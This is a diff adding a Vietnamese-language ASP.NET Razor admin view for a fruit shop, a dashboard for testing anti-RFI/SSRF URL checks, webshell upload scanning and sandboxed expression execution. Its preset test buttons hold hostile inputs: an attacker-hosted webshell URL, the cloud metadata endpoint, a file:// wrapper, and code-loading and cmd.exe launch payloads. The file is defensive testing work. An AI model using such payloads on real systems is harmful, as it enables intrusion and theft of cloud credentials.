@@ -1,0 +1,354 @@
+@using FruitShop.Services
+@{
+    ViewData["Title"] = "Phòng chống RFI & Thực thi Cách ly (Sandbox)";
+    Layout = "~/Views/Shared/_AdminLayout.cshtml";
+    var blockedEvents = ViewBag.BlockedEvents as IReadOnlyList<RfiBlockedEvent> ?? Array.Empty<RfiBlockedEvent>();
+    var sandboxAudits = ViewBag.SandboxAudits as IReadOnlyList<SandboxExecutionAudit> ?? Array.Empty<SandboxExecutionAudit>();
+    var trustedDomains = ViewBag.TrustedDomains as IReadOnlyCollection<string> ?? Array.Empty<string>();
+}
+
+<style>
+    .rfi-card {
+        background-color: var(--bg-card);
+        border: 1px solid var(--border-color);
+        color: var(--text-main);
+    }
+    .rfi-table {
+        color: var(--text-main) !important;
+        --bs-table-bg: transparent;
+        --bs-table-border-color: var(--border-color);
+    }
+    .rfi-muted {
+        color: var(--text-muted) !important;
+    }
+</style>
+
+<div class="container-fluid py-4">
+    <div class="d-flex flex-wrap justify-content-between align-items-center gap-3 mb-4">
+        <div>
+            <h3 class="fw-bold mb-1">
+                <i class="bi bi-shield-exclamation text-danger me-2"></i>Phòng chống RFI (Remote File Inclusion) &amp; Thực thi Cách ly (Sandbox)
+            </h3>
+            <p class="rfi-muted small mb-0">
+                Chặn nạp tệp/URL từ bên ngoài, kiểm soát chặt tệp tải lên chống Webshell/Backdoor, giới hạn Outbound Allowlist và cách ly vùng xử lý tự giải phóng.
+            </p>
+        </div>
+        <a asp-controller="AdminAddon" asp-action="Index" class="btn btn-outline-primary btn-sm px-3">
+            <i class="bi bi-shield-check me-1"></i>Quét Add-on (.zip)
+        </a>
+    </div>
+
+    <!-- KPI Cards -->
+    <div class="row g-3 mb-4">
+        <div class="col-md-4">
+            <div class="rfi-card rounded-4 p-3 shadow-sm h-100">
+                <div class="small rfi-muted text-uppercase fw-semibold mb-1">Lượt chặn RFI / SSRF / Webshell</div>
+                <div class="fw-bold fs-4 text-danger" id="kpi-blocked-count">@blockedEvents.Count lượt chặn</div>
+                <div class="small rfi-muted">Bảo vệ ở Middleware + UploadSecurityService + web.config</div>
+            </div>
+        </div>
+        <div class="col-md-4">
+            <div class="rfi-card rounded-4 p-3 shadow-sm h-100">
+                <div class="small rfi-muted text-uppercase fw-semibold mb-1">Phiên Sandbox đã giải phóng</div>
+                <div class="fw-bold fs-4 text-success" id="kpi-sandbox-count">
+                    @sandboxAudits.Count(a => a.IsReleased) / @sandboxAudits.Count phiên
+                </div>
+                <div class="small rfi-muted">CollectibleALC + EphemeralWorkspace / Docker --network=none</div>
+            </div>
+        </div>
+        <div class="col-md-4">
+            <div class="rfi-card rounded-4 p-3 shadow-sm h-100">
+                <div class="small rfi-muted text-uppercase fw-semibold mb-1">Tên miền Outbound tin cậy (Allowlist)</div>
+                <div class="d-flex flex-wrap gap-1 mt-1">
+                    @foreach (var d in trustedDomains)
+                    {
+                        <span class="badge bg-success-subtle text-success border border-success">@d</span>
+                    }
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Interactive Verification Panels -->
+    <div class="row g-4 mb-4">
+        <!-- 1. Test Outbound URL / Anti-SSRF & Anti-RFI -->
+        <div class="col-lg-4">
+            <div class="rfi-card rounded-4 p-3 shadow-sm h-100">
+                <h6 class="fw-bold mb-2"><i class="bi bi-globe2 text-primary me-2"></i>1. Kiểm tra Nguồn URL Bên Ngoài (Anti-RFI / SSRF)</h6>
+                <p class="small rfi-muted mb-3">Chỉ cho phép HTTPS tới danh sách Allowlist và chặn toàn bộ IP nội bộ / Metadata.</p>
+                <form id="form-test-url">
+                    @Html.AntiForgeryToken()
+                    <div class="mb-2">
+                        <label class="form-label small fw-semibold">URL cần kiểm tra:</label>
+                        <input type="text" id="input-test-url" name="url" class="form-control form-control-sm" value="http://169.254.169.254/latest/meta-data/" />
+                    </div>
+                    <div class="d-flex flex-wrap gap-1 mb-3">
+                        <button type="button" class="btn btn-outline-danger btn-xs px-2 py-0 small preset-url" data-url="http://evil-attacker.com/webshell.txt">URL lạ (RFI)</button>
+                        <button type="button" class="btn btn-outline-danger btn-xs px-2 py-0 small preset-url" data-url="http://169.254.169.254/latest/meta-data/">SSRF Metadata</button>
+                        <button type="button" class="btn btn-outline-danger btn-xs px-2 py-0 small preset-url" data-url="file:///C:/Windows/win.ini">file:// Wrapper</button>
+                        <button type="button" class="btn btn-outline-success btn-xs px-2 py-0 small preset-url" data-url="https://res.cloudinary.com/demo/image/upload/sample.jpg">Cloudinary (Allowlist)</button>
+                    </div>
+                    <button type="submit" class="btn btn-primary btn-sm w-100">
+                        <i class="bi bi-search me-1"></i>Kiểm tra URL
+                    </button>
+                </form>
+                <div id="result-test-url" class="mt-3 d-none"></div>
+            </div>
+        </div>
+
+        <!-- 2. Test Upload Backdoor/Webshell Scanner -->
+        <div class="col-lg-4">
+            <div class="rfi-card rounded-4 p-3 shadow-sm h-100">
+                <h6 class="fw-bold mb-2"><i class="bi bi-file-earmark-medical text-danger me-2"></i>2. Kiểm tra Upload Chống Webshell / Backdoor</h6>
+                <p class="small rfi-muted mb-3">Kiểm tra Extension, Double-Extension, MIME, Magic Bytes và chữ ký mã độc.</p>
+                <form id="form-test-upload" enctype="multipart/form-data">
+                    @Html.AntiForgeryToken()
+                    <div class="mb-2">
+                        <label class="form-label small fw-semibold">Ngữ cảnh kiểm soát:</label>
+                        <select id="select-upload-profile" name="profile" class="form-select form-select-sm">
+                            <option value="ProductImage">Ảnh sản phẩm (.jpg, .png, .webp, .gif)</option>
+                            <option value="SpreadsheetImport">Import dữ liệu (.xlsx, .csv)</option>
+                            <option value="PrivateDocument">Tệp đặc thù Private (.pdf, .docx, .xlsx, ảnh)</option>
+                        </select>
+                    </div>
+                    <div class="mb-3">
+                        <label class="form-label small fw-semibold">Chọn tệp kiểm thử (không lưu lên web):</label>
+                        <input type="file" id="input-test-file" name="testFile" class="form-control form-control-sm" required />
+                    </div>
+                    <button type="submit" class="btn btn-danger btn-sm w-100">
+                        <i class="bi bi-shield-check me-1"></i>Quét 5 lớp tệp tải lên
+                    </button>
+                </form>
+                <div id="result-test-upload" class="mt-3 d-none"></div>
+            </div>
+        </div>
+
+        <!-- 3. Isolated Sandbox Execution & Release Timing -->
+        <div class="col-lg-4">
+            <div class="rfi-card rounded-4 p-3 shadow-sm h-100">
+                <h6 class="fw-bold mb-2"><i class="bi bi-box-seam text-success me-2"></i>3. Thực thi Đặc thù Cách ly &amp; Giải phóng Sandbox</h6>
+                <p class="small rfi-muted mb-3">Cấp phát vùng cách ly không mạng/không secrets, chạy tác vụ, giải phóng &amp; đo thời gian.</p>
+                <form id="form-run-sandbox">
+                    @Html.AntiForgeryToken()
+                    <div class="mb-2">
+                        <label class="form-label small fw-semibold">Biểu thức tính giá / hoặc payload RCE thử nghiệm:</label>
+                        <input type="text" id="input-sandbox-expr" name="expression" class="form-control form-control-sm" value="(price * qty) * (1 - discount / 100) + shipping" />
+                    </div>
+                    <div class="d-flex flex-wrap gap-1 mb-2">
+                        <button type="button" class="btn btn-outline-success btn-xs px-2 py-0 small preset-expr" data-expr="(price * qty) * (1 - discount / 100) + shipping">Công thức hợp lệ</button>
+                        <button type="button" class="btn btn-outline-danger btn-xs px-2 py-0 small preset-expr" data-expr="Assembly.LoadFrom('http://evil.com/p.dll')">Thử Assembly.LoadFrom</button>
+                        <button type="button" class="btn btn-outline-danger btn-xs px-2 py-0 small preset-expr" data-expr="Process.Start('cmd.exe')">Thử Process.Start</button>
+                    </div>
+                    <div class="form-check mb-2">
+                        <input class="form-check-input" type="checkbox" id="chk-prefer-docker" name="preferDocker" value="true">
+                        <label class="form-check-label small" for="chk-prefer-docker">
+                            Thử cô lập qua Docker Container (<code>--network=none --read-only</code>)
+                        </label>
+                    </div>
+                    <button type="submit" class="btn btn-success btn-sm w-100">
+                        <i class="bi bi-play-circle me-1"></i>Chạy trong Sandbox &amp; Giải phóng
+                    </button>
+                </form>
+                <div id="result-sandbox" class="mt-3 d-none"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Table 1: Blocked RFI / SSRF / Webshell Events -->
+    <div class="rfi-card rounded-4 overflow-hidden shadow-sm mb-4">
+        <div class="p-3 border-bottom d-flex justify-content-between align-items-center">
+            <h5 class="fw-bold mb-0"><i class="bi bi-shield-x text-danger me-2"></i>Nhật ký chặn RFI / Nạp mã bên ngoài / Webshell</h5>
+            <button type="button" class="btn btn-sm btn-outline-secondary" onclick="window.location.reload()">
+                <i class="bi bi-arrow-clockwise me-1"></i>Làm mới nhật ký
+            </button>
+        </div>
+        <div class="table-responsive">
+            <table class="table rfi-table table-hover align-middle mb-0">
+                <thead>
+                    <tr class="small text-uppercase rfi-muted">
+                        <th>Thời gian</th>
+                        <th>Phân loại</th>
+                        <th>IP &amp; Method</th>
+                        <th>Đường dẫn &amp; Tham số</th>
+                        <th>Payload</th>
+                        <th>Luật chặn</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    @if (blockedEvents.Any())
+                    {
+                        foreach (var ev in blockedEvents)
+                        {
+                            <tr>
+                                <td class="small rfi-muted">@ev.TimestampUtc.ToLocalTime().ToString("dd/MM/yyyy HH:mm:ss")</td>
+                                <td><span class="badge bg-danger">@ev.Category</span></td>
+                                <td class="small"><code>@ev.ClientIp</code> <span class="badge bg-secondary">@ev.Method</span></td>
+                                <td class="small"><code>@ev.Path</code> &bull; <strong>@ev.ParameterName</strong></td>
+                                <td class="small"><code class="text-danger">@ev.RawPayload</code></td>
+                                <td class="small">@ev.MatchedRule</td>
+                            </tr>
+                        }
+                    }
+                    else
+                    {
+                        <tr>
+                            <td colspan="6" class="text-center rfi-muted py-4">Chưa có lượt tấn công RFI/Webshell nào bị chặn trong phiên chạy hiện tại.</td>
+                        </tr>
+                    }
+                </tbody>
+            </table>
+        </div>
+    </div>
+
+    <!-- Table 2: Sandbox Execution & Release Timing -->
+    <div class="rfi-card rounded-4 overflow-hidden shadow-sm">
+        <div class="p-3 border-bottom d-flex justify-content-between align-items-center">
+            <h5 class="fw-bold mb-0"><i class="bi bi-cpu text-success me-2"></i>Nhật ký Thực thi Cách ly (Sandbox) &amp; Thời gian Giải phóng</h5>
+            <span class="badge bg-success-subtle text-success border border-success">@sandboxAudits.Count phiên thực thi</span>
+        </div>
+        <div class="table-responsive">
+            <table class="table rfi-table table-hover align-middle mb-0">
+                <thead>
+                    <tr class="small text-uppercase rfi-muted">
+                        <th>Mã phiên</th>
+                        <th>Thời điểm</th>
+                        <th>Chế độ cách ly</th>
+                        <th>Trạng thái</th>
+                        <th>Thực thi / Giải phóng (ms)</th>
+                        <th>Giải phóng vùng nhớ</th>
+                        <th>Chi tiết</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    @if (sandboxAudits.Any())
+                    {
+                        foreach (var a in sandboxAudits)
+                        {
+                            <tr>
+                                <td><code>@a.ExecutionId</code></td>
+                                <td class="small rfi-muted">@a.StartedAtUtc.ToLocalTime().ToString("dd/MM/yyyy HH:mm:ss")</td>
+                                <td class="small">@a.IsolationMode</td>
+                                <td>
+                                    <span class="badge @(a.Status == "Success" ? "bg-success" : "bg-danger")">@a.Status</span>
+                                </td>
+                                <td class="small">
+                                    Exec: <strong>@a.ExecutionMs ms</strong> &bull;
+                                    Release: <strong class="text-success">@a.TeardownMs ms</strong><br />
+                                    <span class="rfi-muted">Tổng vòng đời: @a.TotalLifetimeMs ms</span>
+                                </td>
+                                <td class="small">
+                                    @if (a.IsReleased && a.ResidualFilesCount == 0)
+                                    {
+                                        <span class="badge bg-success">Đã giải phóng (0 tệp tồn dư)</span>
+                                    }
+                                    else
+                                    {
+                                        <span class="badge bg-warning text-dark">Còn @a.ResidualFilesCount tệp</span>
+                                    }
+                                </td>
+                                <td class="small">@a.Summary</td>
+                            </tr>
+                        }
+                    }
+                    else
+                    {
+                        <tr>
+                            <td colspan="7" class="text-center rfi-muted py-4">Chưa có phiên thực thi Sandbox nào. Hãy chạy thử ở khung số 3 phía trên.</td>
+                        </tr>
+                    }
+                </tbody>
+            </table>
+        </div>
+    </div>
+</div>
+
+@section Scripts {
+    <script>
+        (function () {
+            document.querySelectorAll('.preset-url').forEach(btn => {
+                btn.addEventListener('click', () => {
+                    document.getElementById('input-test-url').value = btn.dataset.url;
+                });
+            });
+
+            document.querySelectorAll('.preset-expr').forEach(btn => {
+                btn.addEventListener('click', () => {
+                    document.getElementById('input-sandbox-expr').value = btn.dataset.expr;
+                });
+            });
+
+            function getAntiForgeryToken(form) {
+                const input = form.querySelector('input[name="__RequestVerificationToken"]');
+                return input ? input.value : '';
+            }
+
+            function esc(str) {
+                return String(str ?? '')
+                    .replace(/&/g, '&amp;')
+                    .replace(/</g, '&lt;')
+                    .replace(/>/g, '&gt;')
+                    .replace(/"/g, '&quot;')
+                    .replace(/'/g, '&#39;');
+            }
+
+            document.getElementById('form-test-url').addEventListener('submit', async function (e) {
+                e.preventDefault();
+                const box = document.getElementById('result-test-url');
+                const formData = new FormData(this);
+                const res = await fetch('/RfiSecurity/TestOutboundUrl', {
+                    method: 'POST',
+                    headers: { 'RequestVerificationToken': getAntiForgeryToken(this) },
+                    body: formData
+                });
+                const data = await res.json();
+                box.className = 'mt-3 alert small mb-0 ' + (data.allowed ? 'alert-success' : 'alert-danger');
+                box.innerHTML = `<strong>${data.allowed ? 'CHO PHÉP (Allowlist)' : 'ĐÃ CHẶN (Anti-RFI/SSRF)'}:</strong> ${esc(data.reason)}` +
+                    (data.resolvedIps ? `<div class="mt-1">IP phân giải: <code>${esc(data.resolvedIps)}</code></div>` : '');
+                if (typeof data.blockedEventsCount === 'number') {
+                    document.getElementById('kpi-blocked-count').textContent = data.blockedEventsCount + ' lượt chặn';
+                }
+            });
+
+            document.getElementById('form-test-upload').addEventListener('submit', async function (e) {
+                e.preventDefault();
+                const box = document.getElementById('result-test-upload');
+                const formData = new FormData(this);
+                const res = await fetch('/RfiSecurity/TestUploadScan', {
+                    method: 'POST',
+                    headers: { 'RequestVerificationToken': getAntiForgeryToken(this) },
+                    body: formData
+                });
+                const data = await res.json();
+                box.className = 'mt-3 alert small mb-0 ' + (data.allowed ? 'alert-success' : 'alert-danger');
+                box.innerHTML = `<strong>${data.allowed ? 'HỢP LỆ' : 'ĐÃ CHẶN TỆP ĐỘC HẠI'}:</strong> ${esc(data.message)}` +
+                    (data.detectedRule ? `<div class="mt-1">Luật: <code>${esc(data.detectedRule)}</code></div>` : '');
+                if (typeof data.blockedEventsCount === 'number') {
+                    document.getElementById('kpi-blocked-count').textContent = data.blockedEventsCount + ' lượt chặn';
+                }
+            });
+
+            document.getElementById('form-run-sandbox').addEventListener('submit', async function (e) {
+                e.preventDefault();
+                const box = document.getElementById('result-sandbox');
+                const formData = new FormData(this);
+                const res = await fetch('/RfiSecurity/RunSandbox', {
+                    method: 'POST',
+                    headers: { 'RequestVerificationToken': getAntiForgeryToken(this) },
+                    body: formData
+                });
+                const data = await res.json();
+                const a = data.audit;
+                box.className = 'mt-3 alert small mb-0 ' + (a.status === 'Success' ? 'alert-success' : 'alert-danger');
+                box.innerHTML = `
+                    <div><strong>Trạng thái [${esc(a.status)}]</strong> (${esc(a.executionId)})</div>
+                    <div class="mt-1">${esc(a.summary)}</div>
+                    <div class="mt-1 text-muted">
+                        Cấp phát: <strong>${esc(a.allocationMs)} ms</strong> |
+                        Thực thi: <strong>${esc(a.executionMs)} ms</strong> |
+                        Giải phóng: <strong>${esc(a.teardownMs)} ms</strong> |
+                        Đã dọn sạch: <strong>${a.isReleased && a.residualFilesCount === 0 ? 'Có (0 tệp tồn dư)' : 'Không'}</strong>
+                    </div>`;
+            });
+        })();
+    </script>
+}
